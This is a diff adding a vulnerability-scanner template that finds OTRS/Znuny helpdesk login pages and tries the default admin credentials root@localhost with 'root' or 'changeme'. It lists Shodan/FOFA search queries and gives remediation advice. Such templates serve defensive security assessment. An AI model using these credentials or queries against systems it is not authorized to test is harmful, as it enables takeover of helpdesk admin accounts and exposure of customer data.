@@ -1,0 +1,86 @@
+id: otrs-default-login
+
+info:
+  name: OTRS / Znuny - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    OTRS or Znuny (((OTRS)) Community Edition) agent interface accepted a default admin credential. The initial database data of OTRS and Znuny (initial_insert.xml) seeds the admin account root@localhost with the password "root". The web installer of OTRS 5 and later replaces it with a random password, so installs set up from the SQL scripts or from images that load them keep it, as do OTRS 4 and older; the widely used juanluisbaptiste/otrs image sets root@localhost / changeme. The template detects the agent login form on /otrs/ (OTRS, Znuny 6.x) or /znuny/ (Znuny 7.x), then tries one login per pair.
+  impact: |
+    An attacker gets the helpdesk admin account, with access to every ticket and customer record, and can reach code execution through package installation and SysConfig.
+  remediation: |
+    Set a strong password for root@localhost (bin/otrs.Console.pl or bin/znuny.Console.pl Admin::User::SetPassword), or invalidate the account after creating personal admin accounts.
+  reference:
+    - https://github.com/znuny/Znuny/blob/rel-6_5/scripts/database/initial_insert.xml
+    - https://github.com/znuny/Znuny/blob/rel-6_5/Kernel/System/Web/InterfaceAgent.pm
+    - https://github.com/juanluisbaptiste/docker-otrs/blob/master/README.md
+  classification:
+    cpe: cpe:2.3:a:otrs:otrs:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 4
+    vendor: otrs
+    product: otrs
+    shodan-query:
+      - http.title:"Login - Znuny"
+      - http.html:"OTRS AG"
+    fofa-query:
+      - title="Login - Znuny"
+      - body="OTRS AG"
+  tags: default-login,otrs,znuny
+
+flow: http(1) && http(2)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/otrs/index.pl"
+      - "{{BaseURL}}/znuny/index.pl"
+
+    stop-at-first-match: true
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'contains(body, "name=\"Action\" value=\"Login\"")'
+          - 'regex("(?mi)^X-OTRS-Login:", header) || regex("(?mi)^X-Powered-By:\\s*(OTRS|Znuny)", header) || regex("<!--\\s+(OTRS|Znuny(?: LTS)?): Copyright", body)'
+        condition: and
+
+    extractors:
+      - type: regex
+        name: login_path
+        part: body
+        group: 1
+        internal: true
+        regex:
+          - '<form action="(/[^"?]*\.pl)" method="post"[^>]*name="login"'
+
+  - raw:
+      - |
+        POST {{login_path}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Cookie: OTRSBrowserHasCookie=1
+
+        Action=Login&RequestedURL=&Lang=en&TimeZoneOffset=0&User={{url_encode(username)}}&Password={{url_encode(password)}}
+
+    attack: pitchfork
+    payloads:
+      username:
+        - root@localhost
+        - root@localhost
+      password:
+        - root
+        - changeme
+    stop-at-first-match: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 302'
+          - 'regex("(?mi)^Set-Cookie:\\s*(OTRS|Znuny)AgentInterface=[A-Za-z0-9]{16,}", header) || regex("(?mi)^Location:[^\\r\\n]*(OTRS|Znuny)AgentInterface=[A-Za-z0-9]{16,}", header)'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - username + ":" + password
